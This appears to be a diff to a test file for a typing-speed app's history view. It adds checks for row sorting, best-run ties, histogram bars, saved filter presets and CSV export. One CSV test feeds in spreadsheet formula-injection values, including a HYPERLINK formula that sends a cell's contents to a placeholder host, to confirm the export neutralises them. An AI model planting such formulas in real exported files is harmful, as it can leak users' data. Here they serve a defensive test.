@@ -6,7 +6,7 @@
 
 import { analyseRun, perSecondSeries, charStats, wordHistory, smoothSeries, consistency } from "../src/assets/js/engine/metrics.js";
 import { MARK_BACKSPACE, MARK_WORD_BACKSPACE, MARK_PAUSE, MARK_END } from "../src/assets/js/share/codec.js";
-import { buildRows, applyFilter, sortRows, toCsv, histogram } from "../src/assets/js/stats/history.js";
+import { buildRows, applyFilter, sortRows, toCsv, histogram, applyPresetChange } from "../src/assets/js/stats/history.js";
 
 let pass = 0, fail = 0;
 const chk = (ok, name, extra = "") => {
@@ -363,9 +363,53 @@ console.log("\n## History rows, filters, CSV, histogram (node side)");
   chk(lines.some((l) => l.includes(",290,5,2,3,")), "CSV carries the four character counts", lines[1]);
   chk(toCsv([{ ...rows[0], lang: "a,\"b\"" }]).includes("\"a,\"\"b\"\"\""), "CSV quotes a field with a comma or a quote");
   const h = histogram(rows);
-  chk(h.bins.reduce((s, b) => s + b.n, 0) === 5, "every row lands in a bin");
+  chk(h.bins.reduce((s, b) => s + b.n, 0) === 4 && h.flagged === 1, "every clean row lands in a bin, and the flagged one is counted apart", JSON.stringify([h.bins.reduce((s, b) => s + b.n, 0), h.flagged]));
   chk(histogram([]).bins.length === 0, "no rows, no bins");
   chk(histogram(rows.filter((r) => r.wpm < 100)).width === 5 || histogram(rows.filter((r) => r.wpm < 100)).width === 10, "a narrow spread gets narrow bars");
+  const wide = histogram(buildRows([{ at: "2026-01-01T00:00:00Z", wpm: 10 }, { at: "2026-01-02T00:00:00Z", wpm: 400 }]));
+  chk(wide.bins.length <= 15 && wide.bins.length >= 6, "a wide spread is drawn in six to fifteen bars, not forty", `${wide.bins.length} bars of ${wide.width}`);
+}
+
+console.log("\n## History: the reviewed cases");
+{
+  const S = (id, at, over) => ({ id, at, mode: "time", duration: 30, wpm: 60, raw: 62, acc: 97, cons: 70, chars: 300, correctChars: 290, errors: 10, lang: "en-1k", ...over });
+  // Length sorts by number, seconds before words, and rows with no length go last both ways.
+  const lens = buildRows([
+    S("a", "2026-03-01T00:00:00Z", { duration: 120, link: { dur: 120 } }),
+    S("b", "2026-03-02T00:00:00Z", { duration: 15, link: { dur: 15 } }),
+    S("c", "2026-03-03T00:00:00Z", { duration: 60, link: { dur: 60 } }),
+    S("d", "2026-03-04T00:00:00Z", { mode: "words", duration: null, link: { words: 100 } }),
+    S("e", "2026-03-05T00:00:00Z", { mode: "words", duration: null, link: { words: 25 } }),
+    S("f", "2026-03-06T00:00:00Z", { mode: "quote", duration: null }),
+  ]);
+  const asc = sortRows(lens, "len", "asc").map((r) => r.lenLabel || "none").join(" ");
+  const desc = sortRows(lens, "len", "desc").map((r) => r.lenLabel || "none").join(" ");
+  chk(asc === "15s 60s 120s 25 words 100 words none", "Length sorts by number, ascending", asc);
+  chk(desc === "100 words 25 words 120s 60s 15s none", "and descending, with a row of no length last either way", desc);
+  // Old runs without counts go last when sorting by mistakes, both ways.
+  const cs = buildRows([S("x", "2026-03-01T00:00:00Z", {}), S("y", "2026-03-02T00:00:00Z", { cs: [290, 0, 0, 0] }), S("z", "2026-03-03T00:00:00Z", { cs: [280, 3, 1, 1] })]);
+  chk(sortRows(cs, "cs", "asc").map((r) => r.id).join("") === "yzx" && sortRows(cs, "cs", "desc").map((r) => r.id).join("") === "zyx", "runs recorded before the counts sort last, not first", sortRows(cs, "cs", "asc").map((r) => r.id).join(""));
+  // A tie goes to the earlier run (rows arrive newest first).
+  const tie = buildRows([S("new", "2026-05-01T00:00:00Z", { wpm: 84.4 }), S("old", "2026-03-01T00:00:00Z", { wpm: 84.4 })]);
+  chk(tie.find((r) => r.id === "old").pb && !tie.find((r) => r.id === "new").pb, "a tie for a best goes to the earlier run, as on the results card");
+  // The word list is part of a best only where the text came from it.
+  const q = buildRows([
+    S("q1", "2026-03-01T00:00:00Z", { mode: "quote", duration: null, wpm: 90, lang: "en-1k" }),
+    S("q2", "2026-03-02T00:00:00Z", { mode: "quote", duration: null, wpm: 60, lang: "de-1k" }),
+    S("t1", "2026-03-03T00:00:00Z", { wpm: 90, lang: "en-1k" }),
+    S("t2", "2026-03-04T00:00:00Z", { wpm: 60, lang: "de-1k" }),
+  ]);
+  chk(q.find((r) => r.id === "q1").pb && !q.find((r) => r.id === "q2").pb, "two quotes typed under different lists are one kind of run: one best");
+  chk(q.find((r) => r.id === "t1").pb && q.find((r) => r.id === "t2").pb, "two timed tests under different lists are two kinds: two bests");
+  // Spreadsheet formulas are neutralised; numbers are not touched.
+  const evil = toCsv([{ ...cs[0], mode: "-1-1", lang: "=HYPERLINK(\"https://x.invalid/?\"&A2,\"x\")", layout: "@SUM(1+1)", id: "+cmd", wpm: -3 }]).split("\r\n")[1];
+  chk(evil.startsWith("'+cmd,") && evil.includes(",'-1-1,") && evil.includes("\"'=HYPERLINK(") && evil.includes(",'@SUM(1+1),") && evil.includes(",-3,"), "CSV text that a spreadsheet would run as a formula starts with an apostrophe; a negative number stays a number", evil.slice(0, 160));
+  // Preset changes apply to the stored list, by name.
+  const stored = [{ name: "Quotes", f: { mode: "quote" } }, { name: "Timed", f: { mode: "time" } }];
+  const saved = applyPresetChange(stored, { type: "save", name: "German", f: { lang: "de-1k" } });
+  chk(saved.map((p) => p.name).join() === "Quotes,Timed,German", "saving a preset adds to the list as stored, keeping one saved elsewhere", saved.map((p) => p.name).join());
+  chk(applyPresetChange(saved, { type: "delete", name: "Quotes" }).map((p) => p.name).join() === "Timed,German", "deleting removes by name, not by position");
+  chk(applyPresetChange(stored, { type: "save", name: "Timed", f: { mode: "time", len: "d:60" } })[1].f.len === "d:60", "saving under an existing name replaces it");
 }
 
 console.log(`\n${pass} passed, ${fail} failed`);
